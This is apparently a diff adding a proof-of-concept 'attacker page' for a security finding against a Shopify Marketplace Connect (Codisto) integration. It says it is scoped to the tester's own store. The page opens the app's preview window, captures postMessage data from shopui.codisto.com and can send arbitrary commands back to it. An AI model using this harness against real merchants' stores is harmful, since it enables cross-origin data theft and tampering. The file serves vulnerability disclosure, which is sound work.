@@ -1,0 +1,13 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Attacker page (1229)</title>
+<style>body{font:16px sans-serif;margin:24px}pre{font-size:15px;white-space:pre-wrap;word-break:break-all;background:#eee;padding:12px}</style>
+<h2>Attacker's page</h2>
+<p>Security test for finding 1229, only against the tester's own store xenoids-sh4-a. The button opens the store's Marketplace Connect. What the planted script sends arrives below.</p>
+<button id=b style="font-size:20px">Show the product preview</button>
+<pre id=o>nothing received yet</pre>
+<script>
+let w,src;
+b.onclick=()=>{w=open('https://admin.shopify.com/store/xenoids-sh4-a/apps/shopify-marketplace-connect/ebay/preview/21')};
+onmessage=e=>{if(e.origin!='https://shopui.codisto.com')return;src=e.source;if(o.textContent=='nothing received yet')o.textContent='';o.textContent+='from '+e.origin+':\n'+(typeof e.data=='string'?e.data:JSON.stringify(e.data,null,1))+'\n\n'};
+function run(c){src.postMessage(c,'https://shopui.codisto.com')}
+</script>
